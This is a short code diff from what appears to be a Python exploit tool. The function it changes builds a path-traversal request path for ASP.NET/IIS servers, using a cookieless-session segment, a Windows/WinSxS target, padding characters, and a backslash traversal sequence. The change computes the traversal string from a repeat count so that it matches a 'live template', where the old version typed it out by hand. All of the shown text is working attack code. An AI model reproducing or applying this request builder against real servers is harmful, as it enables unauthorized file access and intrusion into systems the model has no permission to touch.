@@ -136,11 +136,15 @@ def build_request_path(winsxs_target, code):
     not appended here: different builds and components use different stock pages
     (default.aspx, error.aspx, WebFeed.aspx, ...).
     """
+    # Path-traversal climb back out of the fake "sss.../" segment to the real
+    # page: "..?\" + 13x "..\" + "..?x"  (14 backslashes). The exact count must
+    # match the live template; building it avoids miscounting literal escapes.
+    traversal = "/..?\\" + "..\\" * 13 + "..?x"
     tail = ("/.../.../.../.../.../.../.../.../Windows/WinSxS/"
             + winsxs_target
             + "/"
             + "s" * 42
-            + "/..?\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..?x")
+            + traversal)
     return encode_path("/(X(A))/" + code + tail)
 
 
